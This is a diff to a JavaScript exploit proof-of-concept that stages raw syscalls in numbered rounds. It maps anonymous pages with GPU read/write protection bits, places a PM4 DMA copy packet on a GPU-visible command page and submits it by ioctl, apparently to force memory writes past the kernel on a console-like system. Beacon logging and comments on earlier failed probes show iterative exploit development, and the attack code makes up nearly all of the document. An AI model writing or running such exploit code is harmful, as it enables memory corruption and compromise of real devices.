@@ -38,14 +38,14 @@
 function gu_run() {
   const T = native_context.targets;
   const r = globalThis.POC_ROUND || 0;
-  if (r === 0) globalThis.POC_ROUNDS = 14;
+  if (r === 0) globalThis.POC_ROUNDS = 15;
 
   if (!globalThis.GU) {
     globalThis.GU = {
       MMAP: 477, OPEN: 5, FTRUNCATE: 480, SHM_OPEN: 482, IOCTL: 54, NANOSLEEP: 240,
-      PROT_R: 1, PROT_W: 2, PROT_GPU_R: 0x10, MAP_SHARED: 1, MAP_PRIVATE: 2, MAP_ANON: 0x1000, O_RDWR: 2,
+      PROT_R: 1, PROT_W: 2, PROT_GPU_R: 0x10, PROT_GPU_W: 0x20, MAP_SHARED: 1, MAP_PRIVATE: 2, MAP_ANON: 0x1000, O_RDWR: 2,
       GC_SUBMIT: 0xc0108102,
-      page: 0, P: 'na', W: 'na', D: 'na', done: false,
+      page: 0, P: 'na', W: 'na', D: 'na', C: 'na', e_C: 'na', done: false,
       gcfd: 'na', e_gc: 'na', shmfd: 'na', e_shm: 'na', ftr: 'na', e_ftr: 'na',
       e_P: 'na', e_W: 'na', e_D: 'na', wGot: null, pGot: null, io: 'na', e_io: 'na', dGot: null,
       argChanged: 'na', dSent: 'na', dOdd: 'na', dFirstOdd: 'na',
@@ -208,9 +208,11 @@ function gu_run() {
       flush_beacons();
       if (!landed) { finish('VOID_plain_write_did_not_land'); plan = getpid(); }
       else {
-        beacon('GU_CALL', 'op=mmap_dest|prot=3|MAP_ANON|len=0x4000');
+        // the destination must be in the GPU's page table too: probe722 maps DST 0x33 (R|W|GPU_R|GPU_W).
+        // p919/p920 used prot 3 with no GPU bit -- the GPU had nowhere to write. Never measured on 14.10.
+        beacon('GU_CALL', 'op=mmap_dest|prot=0x33|MAP_ANON|len=0x4000|warn=PROT_GPU_W_on_anon_never_measured');
         flush_beacons();
-        plan = [sc(K.MMAP, [0, 0x4000, 3, K.MAP_ANON, 0xffffffff, 0]), call(T.errno_fn, [])];
+        plan = [sc(K.MMAP, [0, 0x4000, K.PROT_R | K.PROT_W | K.PROT_GPU_R | K.PROT_GPU_W, K.MAP_ANON, 0xffffffff, 0]), call(T.errno_fn, [])];
       }
     }
   } else if (r === 9) {
@@ -229,8 +231,27 @@ function gu_run() {
         flush_beacons();
         if (!pop) { finish('GPU_PAGE_NOT_POPULATED'); plan = getpid(); }
         else {
+          // the command page: the GPU reads the PM4 packet from it. probe722 maps CMD 0x13 (R|W|GPU_R).
+          // p919/p920 painted the packet on a plain anonymous page the GPU cannot see.
+          beacon('GU_CALL', 'op=mmap_cmd|prot=0x13|MAP_ANON|len=0x4000|warn=PROT_GPU_R_on_anon_never_measured');
+          flush_beacons();
+          plan = [sc(K.MMAP, [0, 0x4000, K.PROT_R | K.PROT_W | K.PROT_GPU_R, K.MAP_ANON, 0xffffffff, 0]), call(T.errno_fn, [])];
+        }
+      }
+    }
+  } else if (r === 10) {
+    if (K.done) { plan = getpid(); }
+    else {
+      K.C = s64(P[1]); K.e_C = errnoAt(P[2]);
+      beacon('GU_R8b', 'C=' + hx(K.C) + '|errno=' + code(K.C, K.e_C) + '|done=1');
+      flush_beacons();
+      if (K.C === -1) { finish('cmd_mmap_refused'); plan = getpid(); }
+      else {
           // the timespec for the nanosleep goes on the scratch page at +0x100: {0, 200000000}
-          const pkt = K.page + 0x80, ibd = K.page + 0xc0, arg = K.page + 0x40, ts = K.page + 0x100;
+          // ONLY the packet lives on the command page (the GPU reads it). The ibd and the arg are read by the
+          // KERNEL with copyin: probe722 keeps them in plain malloc'd memory (p722M, L125/L347/L348), so here
+          // they stay on the CPU scratch page, as p919/p920 had them. ts is read by the CPU too.
+          const pkt = K.C, ibd = K.page + 0xc0, arg = K.page + 0x40, ts = K.page + 0x100;
           const lo32 = v => BigInt.asUintN(32, v), hi32 = v => BigInt.asUintN(32, v >> 32n);
           const src = BigInt(K.P), dst = BigInt(K.D);
           const dw = [K.HDR, K.CTRL, lo32(src), hi32(src), lo32(dst), hi32(dst), 0x4000n, 0n];   // length 0x4000: gist L116 and probe722 L162 both pass it (p919/p920 sent 0x1000)
@@ -247,10 +268,9 @@ function gu_run() {
           ];
           beacon('GU_CALL', 'op=paint_packet|pkt=' + hx(pkt) + '|ibd=' + hx(ibd) + '|arg=' + hx(arg) + '|ts=' + hx(ts) + '|src=' + hx(K.P) + '|dst=' + hx(K.D) + '|hdr=0x' + K.HDR.toString(16));
           flush_beacons();
-        }
       }
     }
-  } else if (r === 10) {
+  } else if (r === 11) {
     if (K.done) { plan = getpid(); }
     else {
       const pkt = K.pktAddr, ibd = K.ibdAddr, arg = K.argAddr, ts = K.tsAddr;
@@ -285,7 +305,7 @@ function gu_run() {
         plan = [sc(K.IOCTL, [K.gcfd, K.GC_SUBMIT, arg]), call(T.errno_fn, []), sc(K.NANOSLEEP, [ts, 0]), getpid()[0]];
       }
     }
-  } else if (r === 11) {
+  } else if (r === 12) {
     if (K.done) { plan = getpid(); }
     else {
       K.io = s64(P[1]); K.e_io = errnoAt(P[2]);
@@ -295,7 +315,7 @@ function gu_run() {
       flush_beacons();
       plan = getpid();
     }
-  } else if (r === 12) {
+  } else if (r === 13) {
     if (K.done) { plan = getpid(); }
     else {
       const pkt = K.pktAddr, ibd = K.ibdAddr, arg = K.argAddr;
@@ -350,7 +370,7 @@ function gu_run() {
 }
 
 function gu_done() {
-  return (globalThis.POC_ROUND || 0) >= 12 || (globalThis.GU && globalThis.GU.done === true);
+  return (globalThis.POC_ROUND || 0) >= 13 || (globalThis.GU && globalThis.GU.done === true);
 }
 
 var poc_run = gu_run;
